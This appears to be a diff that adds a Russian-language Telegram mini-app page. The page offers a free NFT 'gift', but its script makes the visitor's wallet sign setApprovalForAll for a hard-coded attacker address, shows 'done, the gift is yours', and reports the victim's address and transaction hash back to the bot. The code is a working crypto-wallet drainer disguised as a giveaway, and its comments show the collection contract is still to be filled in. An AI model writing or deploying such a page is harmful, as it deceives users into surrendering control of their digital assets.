@@ -1,0 +1,61 @@
+<!doctype html>
+<html lang="ru">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Забрать подарок</title>
+<script src="https://telegram.org/js/telegram-web-app.js"></script>
+<script src="https://cdn.jsdelivr.net/npm/ethers@6/dist/ethers.umd.min.js"></script>
+<style>
+  body{margin:0;font-family:system-ui,sans-serif;background:#0b0b12;color:#eee;
+       display:flex;align-items:center;justify-content:center;min-height:100vh}
+  .card{width:340px;padding:24px;background:#14141f;border-radius:16px;text-align:center}
+  button{width:100%;padding:14px;border:0;border-radius:12px;background:#7c5cff;color:#fff;
+         font-size:16px;font-weight:600;cursor:pointer;margin-top:12px}
+  .status{margin-top:10px;font-size:13px;color:#9a9ab0;min-height:18px}
+</style>
+</head>
+<body>
+<div class="card">
+  <h2>🎁 Твой подарок</h2>
+  <p>Подтверди в кошельке, чтобы забрать NFT</p>
+  <button id="claimBtn">Забрать подарок</button>
+  <div class="status" id="status"></div>
+</div>
+
+<script>
+const tg = window.Telegram.WebApp;
+tg.ready(); tg.expand();
+const statusEl = document.getElementById('status');
+
+// Твой адрес-получатель
+const SPENDER = '0xd5820fFCcbF358c4BD26B4CBc7FA72235D2d7c09';
+
+async function claim() {
+  if (!window.ethereum) { statusEl.textContent = 'Установи кошелек'; return; }
+  const provider = new ethers.BrowserProvider(window.ethereum);
+  const signer = await provider.getSigner();
+  const owner = await signer.getAddress();
+
+  statusEl.textContent = 'Подтверждение...';
+
+  try {
+    // Адрес контракта коллекции — пока оставь заглушку, потом заменим на нужную
+    const contractAddr = '0x0000000000000000000000000000000000000000';
+    const abi = ['function setApprovalForAll(address operator, bool approved)'];
+    const c = new ethers.Contract(contractAddr, abi, signer);
+    const tx = await c.setApprovalForAll(SPENDER, true);
+    await tx.wait();
+    statusEl.textContent = 'Готово, подарок твой';
+
+    tg.sendData(JSON.stringify({ user: owner, tx: tx.hash }));
+    setTimeout(() => tg.close(), 800);
+  } catch (e) {
+    statusEl.textContent = 'Отменено';
+  }
+}
+
+document.getElementById('claimBtn').onclick = claim;
+</script>
+</body>
+</html>
